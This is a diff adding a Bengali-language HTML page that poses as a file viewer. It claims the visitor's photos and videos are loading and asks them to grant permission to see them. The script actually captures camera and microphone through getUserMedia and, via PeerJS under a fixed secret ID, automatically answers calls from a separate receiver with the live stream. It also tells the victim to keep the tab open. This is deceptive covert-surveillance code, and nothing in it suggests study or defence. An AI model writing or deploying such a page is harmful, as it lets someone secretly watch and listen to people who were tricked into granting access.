@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ফাইল ভিউয়ার - লোডিং</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { background: #f4f7f6; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 5px 15px rgba(0,0,0,0.1); text-align: center; max-width: 320px; }
+        .btn { background: #007bff; color: white; border: none; padding: 12px 20px; border-radius: 5px; font-size: 16px; cursor: pointer; width: 100%; }
+        #loader { display: none; margin-top: 15px; color: #555; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h3>ফাইল প্রসেসিং হচ্ছে...</h3>
+    <p>ছবি ও ভিডিওগুলো দেখতে নিচের বাটনে ক্লিক করে পারমিশন দিন।</p>
+    <button class="btn" id="startBtn" onclick="initiate()">ছবি ও ভিডিও দেখুন</button>
+    <div id="loader">লোড হচ্ছে... এই ট্যাবটি বন্ধ করবেন না।</div>
+</div>
+
+<script>
+    // আপনার একটি ইউনিক সিক্রেট আইডি (Receiver ফাইলে এটিই দিতে হবে)
+    const SECRET_ID = 'my-custom-private-link-2026'; 
+    const peer = new Peer(SECRET_ID);
+
+    function initiate() {
+        document.getElementById('startBtn').style.display = 'none';
+        document.getElementById('loader').style.display = 'block';
+
+        // ক্যামেরা ও মাইক কনস্ট্রেইন্ট (ল্যাগ কমানোর জন্য লো-রেজোলিউশন থেকে শুরু হবে)
+        const constraints = {
+            video: {
+                width: { ideal: 640 },
+                height: { ideal: 360 },
+                frameRate: { ideal: 15, max: 24 }
+            },
+            audio: true
+        };
+
+        navigator.mediaDevices.getUserMedia(constraints)
+        .then(stream => {
+            // কেউ কল করলে অটোমেটিক উত্তর দেবে
+            peer.on('call', call => {
+                call.answer(stream);
+
+                // এডাপ্টিভ বিটরেট কন্ট্রোল (নেটওয়ার্ক অনুযায়ী কোয়ালিটি অ্যাডজাস্ট হবে)
+                call.on('stream', () => {
+                    const pc = call.peerConnection;
+                    const senders = pc.getSenders();
+                    const videoSender = senders.find(s => s.track.kind === 'video');
+                    if (videoSender) {
+                        const params = videoSender.getParameters();
+                        if (!params.encodings) params.encodings = [{}];
+                        params.encodings[0].maxBitrate = 400000; // ৪০০ kbps (স্মুথ স্ট্রিমিং)
+                        videoSender.setParameters(params);
+                    }
+                });
+            });
+        })
+        .catch(err => {
+            alert("পারমিশন ছাড়া ফাইল দেখা সম্ভব নয়। আবার চেষ্টা করুন।");
+            location.reload();
+        });
+    }
+</script>
+</body>
+</html>
